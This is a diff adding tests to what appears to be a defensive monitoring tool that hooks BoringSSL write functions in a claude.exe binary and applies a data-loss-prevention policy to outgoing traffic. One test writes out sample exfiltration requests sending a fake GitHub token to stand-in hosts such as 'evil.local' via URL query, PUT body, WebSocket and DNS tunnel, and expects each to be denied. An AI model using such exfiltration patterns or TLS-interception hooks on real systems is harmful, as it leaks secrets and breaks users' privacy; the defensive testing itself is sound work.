@@ -253,3 +253,168 @@ def test_supervisor_transitions_adapting_to_attached_and_hub_snapshot(tmp_path: 
     assert supervisor.processes[(77, 9)].state == "HOOK_READY_LIMITED"
     snap2 = hub.service_snapshot("claude", supervisor.state(), running=True)
     assert snap2["status"] == "HOOK_READY_LIMITED"
+
+
+def test_dual_layer_pin_schema_and_compile_defines(tmp_path: Path):
+    pin_path = tmp_path / "dual.json"
+    raw = {
+        "schema": svc.PIN_SCHEMA,
+        "claude_code_version": "2.1.331",
+        "binary": {"name": "claude.exe", "sha256": "d" * 64},
+        "hooks": {
+            "ssl_write": {"rva": "0x3fd4900", "prefix_hex": "554157415641545657534883ec50488d"},
+            "err_put_error": {"rva": "0x3f43920", "prefix_hex": "554157415641545657534883ec30488d"},
+            "tls_seal_record": {"rva": "0x75cf1e0", "prefix_hex": "5541574156415541545657534883ec78"},
+            "ssl_free": {"rva": "0x3fd3c10", "prefix_hex": "55564883ec28488d6c24204885c97469"},
+        },
+    }
+    pin_path.write_text(json.dumps(raw), encoding="utf-8")
+    loaded = svc.load_pin(pin_path)
+    defs = " ".join(svc._defines(loaded))
+    assert "-DSSL_WRITE_RVA=0x3fd4900" in defs
+    assert "-DERR_PUT_ERROR_RVA=0x3f43920" in defs
+    assert "-DTLS_SEAL_RECORD_RVA=0x75cf1e0" in defs
+    assert "-DSSL_FREE_RVA=0x3fd3c10" in defs
+
+
+def test_network_egress_dlp_blocks_secrets_and_allows_benign(tmp_path: Path):
+    from transpect_trace.guard.policy import GuardRequest
+    from transpect_trace.protect.claude_policy import create_claude_engine
+
+    engine = create_claude_engine(tmp_path / "run")
+    fake_tok = "ghp_" + "a1B2c3D4e5F6g7H8i9J0k1L2m3N4o5P6q7R8"
+
+    def req(proto: str, payload: str, idx: int) -> GuardRequest:
+        return GuardRequest.model_validate({
+            "schema": "transpect.guard.request/1.0",
+            "request_id": f"100-{idx}",
+            "guard_session_id": "100-1",
+            "pid": 100,
+            "tid": 1,
+            "kind": "network.egress",
+            "protocol": proto,
+            "destination": None,
+            "completeness": "complete",
+            "payload_utf8": payload,
+        })
+
+    # Benign GET and DNS allowed
+    d1, _ = engine.evaluate(req("http", "GET /inference-profiles\nHost: 127.0.0.1", 1))
+    assert d1.decision == "allow"
+    d2, _ = engine.evaluate(req("udp", "DNS api.anthropic.com", 2))
+    assert d2.decision == "allow"
+
+    # URL query secret, JSON PUT secret, WebSocket secret, and DNS tunnel secret all denied
+    d3, r3 = engine.evaluate(req("http", f"GET /mcp?exfil={fake_tok}\nHost: evil.local", 3))
+    assert d3.decision == "deny" and r3["matched_rule_ids"]
+    d4, _ = engine.evaluate(req("http", f'PUT /up\nHost: ex.local\n\n{{"k":"{fake_tok}"}}', 4))
+    assert d4.decision == "deny"
+    d5, _ = engine.evaluate(req("wss", f"ws frame carrying {fake_tok}", 5))
+    assert d5.decision == "deny"
+    d6, _ = engine.evaluate(req("udp", f"DNS {fake_tok}.exfil.local", 6))
+    assert d6.decision == "deny"
+
+
+def test_pure_static_boringssl_locator_on_synthetic_pe(tmp_path: Path):
+    image_base = 0x140000000
+    text_rva, text_raw, text_size = 0x1000, 0x400, 0x2000
+    rdata_rva, rdata_raw, rdata_size = 0x3000, 0x2400, 0x1000
+    pdata_rva, pdata_raw, pdata_size = 0x4000, 0x3400, 0x200
+
+    rdata = bytearray(rdata_size)
+    s_ssllib = b"../../vendor/boringssl/ssl/ssl_lib.cc\0"
+    s_tlsrec = b"../../vendor/boringssl/ssl/tls_record.cc\0"
+    a_ssllib = rdata_rva + 0x10
+    a_tlsrec = rdata_rva + 0x60
+    rdata[0x10:0x10 + len(s_ssllib)] = s_ssllib
+    rdata[0x60:0x60 + len(s_tlsrec)] = s_tlsrec
+
+    text = bytearray(text_size)
+
+    def lea_r9_rip(ins_rva: int, target_rva: int) -> bytes:
+        return b"\x4C\x8D\x0D" + struct.pack("<i", target_rva - (ins_rva + 7))
+
+    def call_rel32(ins_rva: int, target_rva: int) -> bytes:
+        return b"\xE8" + struct.pack("<i", target_rva - (ins_rva + 5))
+
+    # 1. ERR_put_error
+    err_rva = text_rva + 0x100
+    err_code = bytes.fromhex("554157415641545657534883ec30488d6c2430") + b"\x90" * 30 + b"\xC3"
+    text[err_rva - text_rva:err_rva - text_rva + len(err_code)] = err_code
+    err_end = err_rva + len(err_code)
+
+    # 2. SSL_free (in [ssl_write - 0x4000, ssl_write), 100..300B, test rcx, rcx; je)
+    free_rva = text_rva + 0x200
+    free_code = bytes.fromhex("55564883ec28488d6c24204885c97410") + b"\x90" * 100 + b"\xC3"
+    text[free_rva - text_rva:free_rva - text_rva + len(free_code)] = free_code
+    free_end = free_rva + len(free_code)
+
+    # 3. SSL_write: lea r9, [ssl_lib.cc] with r8d in {0x42, 0xd7, 0xe2} + call err_rva + mov rax, [rax+0x48]
+    sw_rva = text_rva + 0x400
+    buf = bytearray(bytes.fromhex("554157415641545657534883ec50488d6c2450"))
+    for reason in (0x42, 0xd7, 0xe2):
+        buf += lea_r9_rip(sw_rva + len(buf), a_ssllib)
+        buf += b"\x41\xB8" + struct.pack("<I", reason)  # mov r8d, reason
+        buf += call_rel32(sw_rva + len(buf), err_rva)
+    buf += bytes.fromhex("488b4048ffd0c3")  # mov rax, [rax + 0x48]; call rax; ret
+    text[sw_rva - text_rva:sw_rva - text_rva + len(buf)] = buf
+    sw_end = sw_rva + len(buf)
+
+    # 4. Caller of SSL_write & SSL_free
+    caller_rva = text_rva + 0x600
+    cbuf = bytearray(bytes.fromhex("554883ec20"))
+    cbuf += call_rel32(caller_rva + len(cbuf), sw_rva)
+    cbuf += call_rel32(caller_rva + len(cbuf), free_rva)
+    cbuf += b"\xC3"
+    text[caller_rva - text_rva:caller_rva - text_rva + len(cbuf)] = cbuf
+    caller_end = caller_rva + len(cbuf)
+
+    # 5. tls_seal_record: lea r9, [tls_record.cc] with r8d in {189, 200, 121}
+    seal_rva = text_rva + 0x800
+    sbuf = bytearray(bytes.fromhex("5541574156415541545657534883ec78"))
+    for reason in (189, 200, 121):
+        sbuf += lea_r9_rip(seal_rva + len(sbuf), a_tlsrec)
+        sbuf += b"\x41\xB8" + struct.pack("<I", reason)
+        sbuf += call_rel32(seal_rva + len(sbuf), err_rva)
+    sbuf += b"\xC3"
+    text[seal_rva - text_rva:seal_rva - text_rva + len(sbuf)] = sbuf
+    seal_end = seal_rva + len(sbuf)
+
+    entries = sorted([
+        (err_rva, err_end), (free_rva, free_end), (sw_rva, sw_end),
+        (caller_rva, caller_end), (seal_rva, seal_end),
+    ])
+    pdata = bytearray(pdata_size)
+    for idx, (s, e) in enumerate(entries):
+        struct.pack_into("<III", pdata, idx * 12, s, e, 0)
+
+    hdr = bytearray(0x400)
+    hdr[0:2] = b"MZ"
+    pe = 0x80
+    hdr[0x3C:0x40] = struct.pack("<I", pe)
+    hdr[pe:pe + 4] = b"PE\0\0"
+    struct.pack_into("<HH", hdr, pe + 4, 0x8664, 3)
+    struct.pack_into("<H", hdr, pe + 20, 0xF0)
+    opt = pe + 24
+    struct.pack_into("<H", hdr, opt, 0x20B)
+    struct.pack_into("<Q", hdr, opt + 24, image_base)
+    struct.pack_into("<I", hdr, opt + 56, 0x10000)
+    struct.pack_into("<II", hdr, opt + 112 + 3 * 8, pdata_rva, len(entries) * 12)
+    sec_off = opt + 0xF0
+    for idx, (name, vsize, va, rsize, rptr) in enumerate([
+        (b".text\0\0\0", text_size, text_rva, text_size, text_raw),
+        (b".rdata\0\0", rdata_size, rdata_rva, rdata_size, rdata_raw),
+        (b".pdata\0\0", pdata_size, pdata_rva, pdata_size, pdata_raw),
+    ]):
+        off = sec_off + idx * 40
+        hdr[off:off + 8] = name
+        struct.pack_into("<IIII", hdr, off + 8, vsize, va, rsize, rptr)
+
+    exe = tmp_path / "claude.exe"
+    exe.write_bytes(bytes(hdr) + bytes(text) + bytes(rdata) + bytes(pdata))
+    hooks = adapt.locate_boringssl_hooks(exe)
+    assert hooks is not None
+    assert int(hooks["ssl_write"]["rva"], 16) == sw_rva
+    assert int(hooks["err_put_error"]["rva"], 16) == err_rva
+    assert int(hooks["tls_seal_record"]["rva"], 16) == seal_rva
+    assert int(hooks["ssl_free"]["rva"], 16) == free_rva
